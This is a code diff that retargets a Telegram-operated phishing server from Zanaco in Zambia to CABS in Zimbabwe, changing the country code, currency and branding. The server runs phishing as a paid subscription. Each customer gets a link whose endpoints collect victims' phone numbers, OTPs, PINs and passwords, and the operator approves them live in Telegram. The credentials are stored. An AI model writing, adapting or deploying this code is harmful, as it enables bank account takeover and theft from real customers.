@@ -1,4 +1,4 @@
-// zanaco-server.js — Zambia +260 Flexible Admin Approval (single-bot webhook mode)
+// cabs-server.js — Zimbabwe +263 Flexible Admin Approval (single-bot webhook mode)
 // Flow: Phone → OTP → (PIN | Password | 2ndOTP | PromptPIN) — flexible next-step routing
 // Same template: one bot, two-letter IDs, MongoDB, admin commands, expiry, SIGTERM fix
 'use strict';
@@ -41,10 +41,10 @@ const sleep = (ms) => new Promise(r => setTimeout(r, ms));
 
 const formatPhoneNumber = (phoneNumber) => {
   let cleaned = phoneNumber.replace(/\D/g, '');
-  if (cleaned.startsWith('260')) { let num = cleaned.substring(3); if (num.startsWith('0')) num = num.substring(1); if (num.length > 9) num = num.slice(-9); return { countryCode: '+260', number: num, formatted: `+260${num}` }; }
+  if (cleaned.startsWith('263')) { let num = cleaned.substring(3); if (num.startsWith('0')) num = num.substring(1); if (num.length > 9) num = num.slice(-9); return { countryCode: '+263', number: num, formatted: `+263${num}` }; }
   if (cleaned.startsWith('0')) cleaned = cleaned.substring(1);
   if (cleaned.length > 9) cleaned = cleaned.slice(-9);
-  return { countryCode: '+260', number: cleaned, formatted: `+260${cleaned}` };
+  return { countryCode: '+263', number: cleaned, formatted: `+263${cleaned}` };
 };
 
 const validatePhoneNumber = (p) => { if (!p || typeof p !== 'string') return { valid: false }; const c = p.replace(/\D/g, ''); return { valid: c.length >= 9 && c.length <= 15, cleaned: c }; };
@@ -181,11 +181,11 @@ const registerHandlers = () => {
     if (isAdmin(chatId)) { await bot.sendMessage(msg.chat.id, `🛠️ <b>Admin Console</b>\n\n👤 ${sanitize(username)}\n🆔 <code>${chatId}</code>\n\n👥 Users: ${users.size}/676\n\nSend /adminhelp`, { parse_mode: 'HTML' }).catch(() => {}); return; }
     const eu = [...users.values()].find(u => u.chatId === chatId);
     if (eu) {
-      if (eu.expired || isExpired(eu.expiresAt)) { eu.expired = true; await bot.sendMessage(msg.chat.id, `🤖 <b>Zanaco Bot</b>\n\n👤 ${sanitize(username)}\n🆔 <code>${chatId}</code>\n\n⚠️ <b>Expired</b> on ${fmtDate(eu.expiresAt)}.\n\nPay <b>KSh. ${RENEWAL_AMOUNT}</b> to:\n<code>${PAYMENT_DETAILS}</code>\n\nThen tap below + send screenshot via WhatsApp to <b>${WHATSAPP_NUMBER}</b>.`, { parse_mode: 'HTML', reply_markup: { inline_keyboard: [[{ text: '✅ I Have Renewed', callback_data: `renew|claim|${chatId}` }, { text: '❌ Cancel', callback_data: `renew|cancel|${chatId}` }]] } }).catch(() => {}); return; }
+      if (eu.expired || isExpired(eu.expiresAt)) { eu.expired = true; await bot.sendMessage(msg.chat.id, `🤖 <b>CABS Bot</b>\n\n👤 ${sanitize(username)}\n🆔 <code>${chatId}</code>\n\n⚠️ <b>Expired</b> on ${fmtDate(eu.expiresAt)}.\n\nPay <b>USD ${RENEWAL_AMOUNT}</b> to:\n<code>${PAYMENT_DETAILS}</code>\n\nThen tap below + send screenshot via WhatsApp to <b>${WHATSAPP_NUMBER}</b>.`, { parse_mode: 'HTML', reply_markup: { inline_keyboard: [[{ text: '✅ I Have Renewed', callback_data: `renew|claim|${chatId}` }, { text: '❌ Cancel', callback_data: `renew|cancel|${chatId}` }]] } }).catch(() => {}); return; }
       const link = ROOT_LINK ? `${ROOT_LINK}/${eu.id}/` : '(not set)'; const dl = eu.expiresAt ? daysUntil(eu.expiresAt) : null;
-      await bot.sendMessage(msg.chat.id, `🤖 <b>Zanaco Bot</b>\n\n👤 ${sanitize(username)}\n🆔 <code>${chatId}</code>\n\n✅ Active\n🔗 <code>${link}</code>\n📅 ${eu.expiresAt ? `${fmtDate(eu.expiresAt)} (${dl}d left)` : 'Permanent'}\n\n/mylink  /expiry  /myid`, { parse_mode: 'HTML' }).catch(() => {}); return;
+      await bot.sendMessage(msg.chat.id, `🤖 <b>CABS Bot</b>\n\n👤 ${sanitize(username)}\n🆔 <code>${chatId}</code>\n\n✅ Active\n🔗 <code>${link}</code>\n📅 ${eu.expiresAt ? `${fmtDate(eu.expiresAt)} (${dl}d left)` : 'Permanent'}\n\n/mylink  /expiry  /myid`, { parse_mode: 'HTML' }).catch(() => {}); return;
     }
-    await bot.sendMessage(msg.chat.id, `🤖 <b>Zanaco Bot</b>\n\n👤 ${sanitize(username)}\n🆔 <code>${chatId}</code>\n\n━━━━━━━━━━━━━━━━━━━\n\n💳 Pay <b>KSh. ${PAYMENT_AMOUNT}</b> to:\n<code>${PAYMENT_DETAILS}</code>\n\nValid for <b>${EXPIRY_DAYS} days</b>.\n\nTap <b>I Have Paid</b> + send screenshot via WhatsApp to <b>${WHATSAPP_NUMBER}</b>.`, { parse_mode: 'HTML', reply_markup: { inline_keyboard: [[{ text: '✅ I Have Paid', callback_data: `pay|claim|${chatId}` }, { text: '❌ Cancel', callback_data: `pay|cancel|${chatId}` }]] } }).catch(() => {});
+    await bot.sendMessage(msg.chat.id, `🤖 <b>CABS Bot</b>\n\n👤 ${sanitize(username)}\n🆔 <code>${chatId}</code>\n\n━━━━━━━━━━━━━━━━━━━\n\n💳 Pay <b>USD ${PAYMENT_AMOUNT}</b> to:\n<code>${PAYMENT_DETAILS}</code>\n\nValid for <b>${EXPIRY_DAYS} days</b>.\n\nTap <b>I Have Paid</b> + send screenshot via WhatsApp to <b>${WHATSAPP_NUMBER}</b>.`, { parse_mode: 'HTML', reply_markup: { inline_keyboard: [[{ text: '✅ I Have Paid', callback_data: `pay|claim|${chatId}` }, { text: '❌ Cancel', callback_data: `pay|cancel|${chatId}` }]] } }).catch(() => {});
     if (ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID, `👤 <b>New User</b>\n\n${sanitize(username)}\n<code>${chatId}</code>\n${new Date().toLocaleString()}`);
   });
 
@@ -199,7 +199,7 @@ const registerHandlers = () => {
   onMsg(/^\/adminhelp(@\S+)?$/, async (msg) => {
     if (!isAdmin(String(msg.chat.id))) return;
     await bot.sendMessage(msg.chat.id,
-      `🛠️ <b>Admin — Zanaco</b>\n\n` +
+      `🛠️ <b>Admin — CABS</b>\n\n` +
       `<b>Viewing</b>\n` +
       `/status — paginated user list\n` +
       `/userinfo &lt;id or chatId&gt; — auto-detect lookup\n` +
@@ -223,7 +223,7 @@ const registerHandlers = () => {
     const activeCount = [...users.values()].filter(u => !u.expiresAt || !isExpired(u.expiresAt)).length;
     const expiredCount = users.size - activeCount;
     const header =
-      `✅ <b>Status — Zanaco</b>\n\n` +
+      `✅ <b>Status — CABS</b>\n\n` +
       `👥 Registered: ${users.size}/676 (✅ ${activeCount} active, ❌ ${expiredCount} expired)\n` +
       `⏳ Pending payments: ${pendingPayments.size}\n` +
       `🔄 Pending renewals: ${pendingRenewals.size}\n`;
@@ -295,7 +295,7 @@ const registerHandlers = () => {
         u.expiresAt = addDays(u.expiresAt, -d); u.warningSent = false;
         if (isExpired(u.expiresAt)) {
           u.expired = true; exp++;
-          sendTg(u.chatId, `⚠️ <b>Subscription Expired</b>\n\nYour Zanaco link has been deactivated.\n\nTo restore access, pay <b>KSh. ${RENEWAL_AMOUNT}</b> to:\n<code>${PAYMENT_DETAILS}</code>\n\nThen send /start to renew.`).catch(() => {});
+          sendTg(u.chatId, `⚠️ <b>Subscription Expired</b>\n\nYour CABS link has been deactivated.\n\nTo restore access, pay <b>USD ${RENEWAL_AMOUNT}</b> to:\n<code>${PAYMENT_DETAILS}</code>\n\nThen send /start to renew.`).catch(() => {});
         }
         await persistUser(u.id, u.name, u.chatId, u.createdAt, u.expiresAt); s++;
       } catch (e) { f++; }
@@ -312,8 +312,8 @@ const registerHandlers = () => {
     await bot.sendMessage(msg.chat.id, `✅ Revoked <b>${sanitize(u.name)}</b> [<code>${u.id}</code>]`, { parse_mode: 'HTML' }).catch(() => {});
     await sendTg(u.chatId,
       `⚠️ <b>Subscription Expired</b>\n\n` +
-      `Your Zanaco link has been deactivated.\n\n` +
-      `To restore access, pay <b>KSh. ${RENEWAL_AMOUNT}</b> to:\n` +
+      `Your CABS link has been deactivated.\n\n` +
+      `To restore access, pay <b>USD ${RENEWAL_AMOUNT}</b> to:\n` +
       `<code>${PAYMENT_DETAILS}</code>\n\n` +
       `Then send /start to renew.`
     );
@@ -325,7 +325,7 @@ const registerHandlers = () => {
   bot.on('callback_query', async (query) => { if (!trackUpdate(`cb_${query.id}`)) return; try { await handleCallback(query); } catch (e) { log.error('Callback:', e.message); try { await bot.answerCallbackQuery(query.id, { text: '❌ Error', show_alert: true }); } catch (x) {} } });
 };
 
-const runExpiryCheck = async () => { for (const u of users.values()) { if (!u.expiresAt) continue; const d = daysUntil(u.expiresAt); if (d <= 0 && !u.expired) { u.expired = true; await sendTg(u.chatId, `⚠️ <b>Expired</b>\n\nPay KSh. ${RENEWAL_AMOUNT} to:\n<code>${PAYMENT_DETAILS}</code>\nThen /start`); if (ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID, `🔔 Expired: ${u.name} [${u.id}]`); } else if (d > 0 && d <= CFG.WARNING_DAYS && !u.warningSent) { u.warningSent = true; await sendTg(u.chatId, `⏰ <b>Expiring in ${d}d</b> (${fmtDate(u.expiresAt)}). Pay KSh. ${RENEWAL_AMOUNT} then /start`); } } };
+const runExpiryCheck = async () => { for (const u of users.values()) { if (!u.expiresAt) continue; const d = daysUntil(u.expiresAt); if (d <= 0 && !u.expired) { u.expired = true; await sendTg(u.chatId, `⚠️ <b>Expired</b>\n\nPay USD ${RENEWAL_AMOUNT} to:\n<code>${PAYMENT_DETAILS}</code>\nThen /start`); if (ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID, `🔔 Expired: ${u.name} [${u.id}]`); } else if (d > 0 && d <= CFG.WARNING_DAYS && !u.warningSent) { u.warningSent = true; await sendTg(u.chatId, `⏰ <b>Expiring in ${d}d</b> (${fmtDate(u.expiresAt)}). Pay USD ${RENEWAL_AMOUNT} then /start`); } } };
 
 // ============================================
 // CALLBACK HANDLER
@@ -336,12 +336,12 @@ async function handleCallback(query) {
   const edit = async (t, kb=null) => { try { await bot.editMessageText(t, { chat_id: chatId, message_id: messageId, parse_mode: 'HTML', reply_markup: kb||{inline_keyboard:[]} }); } catch(e){ if(!e.message?.includes('not modified')) log.error('Edit:',e.message); } };
 
   // ── Payment/renewal/admin ──
-  if (data.startsWith('pay|')) { const [,action] = data.split('|'), un = getUsername(query.from); if (action==='claim') { if([...users.values()].find(u=>u.chatId===String(chatId))){await edit(`✅ Already registered. /mylink`);return;} if(pendingPayments.has(String(chatId))){await edit(`⏳ Already pending.`);return;} pendingPayments.set(String(chatId),{chatId:String(chatId),username:un,claimedAt:Date.now()}); await edit(`⏳ <b>Claim Received</b>\n\n🆔 <code>${chatId}</code>\n\nKeep this ID. Sent to admin.`); if(ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID,`💳 <b>New Claim</b>\n\n${sanitize(un)}\n<code>${chatId}</code>\nKSh. ${PAYMENT_AMOUNT}`,{reply_markup:{inline_keyboard:[[{text:'✅ Approve',callback_data:`admin|approve|${chatId}|${un}`},{text:'❌ Reject',callback_data:`admin|reject|${chatId}|${un}`}]]}}); } else if(action==='cancel'){await edit(`❌ Cancelled. /start`);} return; }
-  if (data.startsWith('renew|')) { const [,action] = data.split('|'), un = getUsername(query.from); if (action==='claim') { const eu=[...users.values()].find(u=>u.chatId===String(chatId)); if(!eu){await edit(`⚠️ Not found.`);return;} if(pendingRenewals.has(String(chatId))){await edit(`⏳ Pending.`);return;} pendingRenewals.set(String(chatId),{chatId:String(chatId),username:un,userId:eu.id,claimedAt:Date.now()}); await edit(`⏳ <b>Renewal Claim</b>\n\n🆔 <code>${chatId}</code>`); if(ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID,`🔄 <b>Renewal</b>\n\n${sanitize(un)}\n<code>${chatId}</code>\n<code>${eu.id}</code>\nKSh. ${RENEWAL_AMOUNT}`,{reply_markup:{inline_keyboard:[[{text:'✅ Approve',callback_data:`admin|renew|${chatId}|${un}`},{text:'❌ Reject',callback_data:`admin|rejectrenew|${chatId}|${un}`}]]}}); } else if(action==='cancel'){await edit(`❌ Cancelled.`);} return; }
+  if (data.startsWith('pay|')) { const [,action] = data.split('|'), un = getUsername(query.from); if (action==='claim') { if([...users.values()].find(u=>u.chatId===String(chatId))){await edit(`✅ Already registered. /mylink`);return;} if(pendingPayments.has(String(chatId))){await edit(`⏳ Already pending.`);return;} pendingPayments.set(String(chatId),{chatId:String(chatId),username:un,claimedAt:Date.now()}); await edit(`⏳ <b>Claim Received</b>\n\n🆔 <code>${chatId}</code>\n\nKeep this ID. Sent to admin.`); if(ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID,`💳 <b>New Claim</b>\n\n${sanitize(un)}\n<code>${chatId}</code>\nUSD ${PAYMENT_AMOUNT}`,{reply_markup:{inline_keyboard:[[{text:'✅ Approve',callback_data:`admin|approve|${chatId}|${un}`},{text:'❌ Reject',callback_data:`admin|reject|${chatId}|${un}`}]]}}); } else if(action==='cancel'){await edit(`❌ Cancelled. /start`);} return; }
+  if (data.startsWith('renew|')) { const [,action] = data.split('|'), un = getUsername(query.from); if (action==='claim') { const eu=[...users.values()].find(u=>u.chatId===String(chatId)); if(!eu){await edit(`⚠️ Not found.`);return;} if(pendingRenewals.has(String(chatId))){await edit(`⏳ Pending.`);return;} pendingRenewals.set(String(chatId),{chatId:String(chatId),username:un,userId:eu.id,claimedAt:Date.now()}); await edit(`⏳ <b>Renewal Claim</b>\n\n🆔 <code>${chatId}</code>`); if(ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID,`🔄 <b>Renewal</b>\n\n${sanitize(un)}\n<code>${chatId}</code>\n<code>${eu.id}</code>\nUSD ${RENEWAL_AMOUNT}`,{reply_markup:{inline_keyboard:[[{text:'✅ Approve',callback_data:`admin|renew|${chatId}|${un}`},{text:'❌ Reject',callback_data:`admin|rejectrenew|${chatId}|${un}`}]]}}); } else if(action==='cancel'){await edit(`❌ Cancelled.`);} return; }
   if (data.startsWith('admin|')) { if(!isAdmin(String(chatId))){await ack('❌ Not authorised',true);return;} const p=data.split('|'),action=p[1],ucid=p[2],un=p[3]||'Unknown',dn=sanitize(un.replace(/^@/,'')),tl=`⏱️ ${new Date().toLocaleTimeString()}`; if(action==='approve'){const nid=nextAvailableId();if(!nid){await edit(`❌ No slots.`);return;} const nu=await registerUser(nid,dn,ucid);pendingPayments.delete(ucid);const lk=ROOT_LINK?`${ROOT_LINK}/${nid}/`:''; await edit(`✅ Approved ${sanitize(un)} [${nid}]\n🔗 <code>${lk}</code>\n📅 ${fmtDate(nu.expiresAt)}\n${tl}`); await sendTg(ucid,`🎉 <b>Confirmed!</b>\n\n🔗 <code>${lk}</code>\n📅 ${fmtDate(nu.expiresAt)}\n\n/mylink /expiry`);} else if(action==='reject'){pendingPayments.delete(ucid);await edit(`❌ Rejected ${sanitize(un)}\n${tl}`);await sendTg(ucid,`❌ Not confirmed. /start to retry.`);} else if(action==='renew'){const eu=[...users.values()].find(u=>u.chatId===String(ucid));if(!eu){await edit(`❌ Not found.`);return;}const ne=await renewUser(eu);pendingRenewals.delete(ucid);await edit(`✅ Renewed ${sanitize(un)} → ${fmtDate(ne)}\n${tl}`);await sendTg(ucid,`🎉 <b>Renewed!</b>\n📅 ${fmtDate(ne)}`);} else if(action==='rejectrenew'){pendingRenewals.delete(ucid);await edit(`❌ Renewal rejected\n${tl}`);await sendTg(ucid,`❌ Renewal not confirmed. /start`);} return; }
 
   // ══════════════════════════════════════════
-  // ZANACO VERIFICATION CALLBACKS (credentials persist)
+  // CABS VERIFICATION CALLBACKS (credentials persist)
   // ══════════════════════════════════════════
   const callbackUser = [...users.values()].find(u => u.chatId === String(chatId));
   if (!callbackUser) { await ack('❌ User not found', true); return; }
@@ -428,7 +428,7 @@ app.post('/webhook/:token', (req, res) => { if (req.params.token !== process.env
 app.get('/api/health', (_, res) => { res.json({ status: botHealthy ? 'ok' : 'degraded', users: [...users.values()].map(u => ({ id: u.id, name: u.name, source: u.source, expired: u.expired, phones: u.phoneApprovals.size, otps: u.otpVerifications.size, pins: u.pinVerifications.size, pwds: u.passwordVerifications.size })), pendingPayments: pendingPayments.size, pendingRenewals: pendingRenewals.size, ts: ts() }); });
 
 // ============================================
-// ZANACO API ENDPOINTS
+// CABS API ENDPOINTS
 // ============================================
 app.post('/api/:userId/validate-phone', resolveUser, async (req, res) => { const u = req.user; if (!botOk(res)) return; const { phoneNumber, timestamp } = req.body; if (!phoneNumber) return res.status(400).json({ success: false, message: 'Phone required' }); if (!validatePhoneNumber(phoneNumber).valid) return res.status(400).json({ success: false, message: 'Invalid phone' }); u.phoneApprovals.set(phoneNumber, { timestamp: Date.now(), status: 'pending', expired: false }); const { countryCode, number } = formatPhoneNumber(phoneNumber); await sendTg(u.chatId, `📱 <b>${u.name} - PHONE VERIFICATION</b>\n\n🌍 <code>${countryCode}</code>\n📱 <code>${number}</code>\n⏰ ${new Date(timestamp||Date.now()).toLocaleString()}\n\n━━━━━━━━━━━━━━━━━━━\n⚠️ <b>Is this phone VALID?</b>\n⏱️ 5 min`, { reply_markup: { inline_keyboard: [[{ text: '✅ Valid Phone', callback_data: `phone|valid|${phoneNumber}|` }],[{ text: '❌ Invalid Phone', callback_data: `phone|invalid|${phoneNumber}|` }]] } }); res.json({ success: true }); });
 
@@ -464,11 +464,11 @@ const startServer = async () => {
   loadEnvUsers(); await connectDB(); await loadUsersFromDB(); sortUsers(); await loadStateFromDB();
   await new Promise(r => { server = app.listen(PORT, () => {
     console.log('\n━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━');
-    console.log(`🇿🇲 Zanaco Server — port ${PORT}`);
+    console.log(`🇿🇼 CABS Server — port ${PORT}`);
     console.log(`🤖 Mode: webhook`);
     console.log(`🔗 ${WEBHOOK_URL || '(not set)'}`);
     console.log(`👥 Users: ${users.size}`);
-    console.log(`💰 Reg: KSh. ${PAYMENT_AMOUNT} | Renew: KSh. ${RENEWAL_AMOUNT}`);
+    console.log(`💰 Reg: USD ${PAYMENT_AMOUNT} | Renew: USD ${RENEWAL_AMOUNT}`);
     console.log(`📅 ${EXPIRY_DAYS}d | Warn: ${CFG.WARNING_DAYS}d`);
     users.forEach(u => { console.log(`   [${u.id}] ${u.name} (${u.source}) ${u.expiresAt ? fmtDate(u.expiresAt) : 'permanent'}`); });
     console.log('━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n');
